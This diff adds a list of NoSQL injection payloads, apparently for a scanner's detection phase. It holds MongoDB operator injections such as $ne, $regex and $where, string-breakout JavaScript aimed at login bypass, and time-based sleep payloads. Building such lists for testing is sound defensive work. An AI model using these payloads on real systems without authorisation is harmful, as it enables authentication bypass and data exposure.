@@ -1,0 +1,55 @@
+# NoSQL injection payloads — OWASP A03:2021 (Phase 12, docs/AGENTIC_DESIGN.md §M.1)
+# Detection only: operator keys ($ne/$gt/$regex/$where/$exists/$in), time-based
+# $where sleep rows and value-form operator JSON strings. No document is read
+# or modified by any payload here.
+
+# ── Error-based / operator value payloads ─────────────────────────────────────
+' || 1==1 || '
+' || 1==2 || '
+' || $ne: '' || '
+' || $gt: '' || '
+' || $regex: '.*' || '
+' || $where: '1==1' || '
+' || $exists: true || '
+' || $in: ['x'] || '
+{"$ne": ""}
+{"$ne": null}
+{"$gt": ""}
+{"$gte": ""}
+{"$lt": "~"}
+{"$regex": "^.*"}
+{"$regex": ".*"}
+{"$where": "1==1"}
+{"$where": "this.a==this.a"}
+{"$exists": true}
+{"$exists": false}
+{"$in": ["x"]}
+{"$in": [""]}
+{"$nin": ["x"]}
+{"$not": {"$eq": "x"}}
+{"$or": []}
+{"$and": []}
+{"$elemMatch": {"$ne": ""}}
+{"$size": 0}
+{"$type": "string"}
+{"$mod": [1, 0]}
+'; return true; var x='
+' || this.password.match(/.*/)//
+' || this.username.match(/.*/)//
+' || 'a'=='a
+' || 'a'=='b
+admin' || '1'=='1
+' && this.password.match(/.*/) && '
+' %00
+'; var y='
+
+# ── Time-based ($where sleep) payloads ────────────────────────────────────────
+' || sleep(5000) || '
+' || sleep(5000) || 'x'=='y
+' || sleep(5000) || '1'=='1
+'; sleep(5000); var x='
+' || sleep(3000) || '
+{"$where": "sleep(5000)||true"}
+{"$where": "sleep(5000) || true"}
+{"$where": "(function(){sleep(5000);return true;})()"}
+'; sleep(5000);'
